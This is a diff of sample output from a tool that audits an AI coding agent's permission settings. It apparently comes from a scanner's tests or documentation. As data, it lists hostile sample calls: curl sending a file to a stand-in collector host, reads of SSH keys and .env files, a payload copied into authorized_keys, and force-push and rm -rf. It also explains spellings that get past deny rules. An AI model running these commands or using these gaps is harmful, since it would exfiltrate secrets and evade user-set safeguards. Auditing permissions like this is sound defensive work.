@@ -1,4 +1,10 @@
 $ python -m permreach scan --root demo --platform posix
+Auto mode asks you about 0 of 16 sample calls
+  3 run without asking you. 7 more are decided by a classifier, a model that runs or blocks them
+  without asking you. 6 are blocked by your settings.
+  In Manual mode, 4 of 16 run without asking.
+  3 exact commands were not assessed.
+
 FILES
   read      user     ~/.claude/settings.json
   read      project  .claude/settings.json
@@ -13,27 +19,28 @@ START MODE  Auto
   and SDK runs start in Manual
 
 REACH  what happens to each sample call: Auto | Manual
+  classifier decides: no prompt; a model runs or blocks the call.
   Arbitrary execution
-    classifier asks       bash -c 'any command'
-    classifier runs       python -c 'any code'
-    classifier asks       node --eval 'any code'
-    classifier asks       npx any-package
-    runs       runs       git -c core.fsmonitor=any-program diff
+    classifier decides  asks     bash -c 'any command'
+    classifier decides  runs     python -c 'any code'
+    classifier decides  asks     node --eval 'any code'
+    classifier decides  asks     npx any-package
+    runs                runs     git -c core.fsmonitor=any-program diff
   Destructive
-    classifier asks       rm -rf build
-    blocked    blocked    git push --force origin main
-    runs       runs       git reset --hard HEAD~1
+    classifier decides  asks     rm -rf build
+    blocked             blocked  git push --force origin main
+    runs                runs     git reset --hard HEAD~1
   Secret read
-    blocked    blocked    cat ~/.ssh/id_ed25519
-    blocked    blocked    Read: ~/.ssh/id_ed25519
-    blocked    blocked    Read: .env
-    blocked    blocked    cat .env
+    blocked             blocked  cat ~/.ssh/id_ed25519
+    blocked             blocked  Read: ~/.ssh/id_ed25519
+    blocked             blocked  Read: .env
+    blocked             blocked  cat .env
   Write outside the project
-    classifier asks       cp payload ~/.ssh/authorized_keys
-    blocked    blocked    Edit: ~/.ssh/authorized_keys
+    classifier decides  asks     cp payload ~/.ssh/authorized_keys
+    blocked             blocked  Edit: ~/.ssh/authorized_keys
   Network egress
-    runs       runs       curl --data-binary @file https://collector.example/
-    classifier asks       WebFetch: collector.example
+    runs                runs     curl --data-binary @file https://collector.example/
+    classifier decides  asks     WebFetch: collector.example
 
 FINDINGS  3 high, 4 medium, 1 low, 0 note
 
@@ -41,8 +48,9 @@ FINDINGS  3 high, 4 medium, 1 low, 0 note
           .claude/settings.local.json:4
           This rule approves `python -c 'any code'` without a prompt. It runs program text given
           on the command line, so the rule allows any program.
-          Runs unprompted in: Manual, Accept edits, Don't ask
-          Applies at once unless git tracks the file.
+          Runs unprompted in: Manual, Accept edits, Don't ask. Applies once this folder or a
+          parent is trusted, and in claude -p runs. If git tracks the file, it counts as a shared
+          file. In Auto this rule is suspended and a classifier decides, without asking you.
           Fix: Replace it with the exact commands you use, such as these.
             Bash(python -m pytest)
             Bash(python -m ruff check .)
@@ -52,7 +60,7 @@ FINDINGS  3 high, 4 medium, 1 low, 0 note
           This rule approves `git -c core.fsmonitor=any-program diff` without a prompt. The `-c`
           option makes git run a program that the command names. It also allows: destructive,
           write outside the project.
-          Runs unprompted in: Manual, Accept edits, Auto, Don't ask
+          Runs unprompted in: Manual, Accept edits, Auto, Don't ask.
           Fix: Replace it with the exact commands you use, such as these.
             Bash(git status *)
             Bash(git diff)
@@ -69,7 +77,7 @@ FINDINGS  3 high, 4 medium, 1 low, 0 note
           `git -C . push example` does what this rule is meant to stop, but the rule does not
           match that spelling, and the allow rule Bash(git:*) in ~/.claude/settings.json approves
           it.
-          Runs unprompted in: Manual, Accept edits, Auto, Don't ask
+          Runs unprompted in: Manual, Accept edits, Auto, Don't ask.
           Fix: Narrow Bash(git:*). A longer deny list cannot cover every spelling; for a real
           boundary use the sandbox or a PreToolUse hook.
 
@@ -78,8 +86,9 @@ FINDINGS  3 high, 4 medium, 1 low, 0 note
           Read and Edit deny rules cover the file tools and recognised commands such as cat. They
           do not cover files a program opens itself, and Bash(python:*) in
           .claude/settings.local.json approves `python -c 'any code'`.
-          Runs unprompted in: Manual, Accept edits, Don't ask
-          Applies at once unless git tracks the file.
+          Runs unprompted in: Manual, Accept edits, Don't ask. Applies once this folder or a
+          parent is trusted, and in claude -p runs. If git tracks the file, it counts as a shared
+          file. In Auto this rule is suspended and a classifier decides, without asking you.
           Fix: Narrow Bash(python:*), or enable the sandbox with allowUnsandboxedCommands set to
           false, which applies these rules to every process a command starts.
 
@@ -93,8 +102,9 @@ FINDINGS  3 high, 4 medium, 1 low, 0 note
           .claude/settings.local.json:5
           This rule approves `curl --output ~/.ssh/authorized_keys https://collector.example/x`
           without a prompt. The `--output` option writes any file. It also allows: network egress.
-          Runs unprompted in: Manual, Accept edits, Auto, Don't ask
-          Applies at once unless git tracks the file.
+          Runs unprompted in: Manual, Accept edits, Auto, Don't ask. Applies once this folder or a
+          parent is trusted, and in claude -p runs. If git tracks the file, it counts as a shared
+          file.
           Fix: Use the WebFetch tool with one rule for each site.
             WebFetch(domain:docs.python.org)
 
@@ -103,6 +113,17 @@ FINDINGS  3 high, 4 medium, 1 low, 0 note
           The server starts with whatever version of @example/issues-server is newest, so a new
           release runs on this machine without review.
           Fix: Fix the version, as in @example/issues-server@1.2.3.
+
+ALLOW RULES
+  risky                Bash(git *)  ~/.claude/settings.json:4
+  exact, not assessed  Bash(npm test)  ~/.claude/settings.json:5
+  no known risky call  WebFetch(domain:docs.python.org)  ~/.claude/settings.json:6
+  no known risky call  Bash(npm run test *)  .claude/settings.json:4
+  no known risky call  Edit(/src/**)  .claude/settings.json:5
+  risky                Bash(python *)  .claude/settings.local.json:4
+  risky                Bash(curl *)  .claude/settings.local.json:5
+  exact, not assessed  Bash(docker compose ps)  .claude/settings.local.json:6
+  exact, not assessed  Bash(rm -rf node_modules)  .claude/settings.local.json:7
 
 MCP SERVERS
   issues  [project, asks before first use]
@@ -113,10 +134,19 @@ COMMANDS THE AGENT RUNS BY ITSELF
     npm run format
 
 NOTES AND LIMITS
+  - Read deny rules do not stop a command that reads files without naming them, such as grep -r
+    pattern . in the folder that holds the file.
   - Policy from the claude.ai admin console, MDM profiles and the Windows registry is not read.
     Such a policy can replace the managed settings file entirely.
   - Command-line flags, plugins, mods, skills' allowed-tools and subagent definitions are not
     read.
   - Symbolic links, output redirections and compound commands are not modelled.
+  - Only the types of the settings that permreach reads are checked, not the whole schema. Claude
+    Code ignores a user, project or local file that its schema refuses; run claude doctor.
+  - Auto mode suspends broad allow rules. The documentation gives examples, not a full list, so
+    'runs' in the Auto column can be a call that the classifier decides.
+  - Environment variables that a settings file sets, such as ANTHROPIC_BASE_URL, are not judged or
+    compared.
   - What a hook or an MCP server does internally is not analysed.
   - A rule with no known risky call is not proven safe. The catalogue of sample calls is finite.
+  - Values that look like credentials are masked. The detection is a heuristic and can miss some.
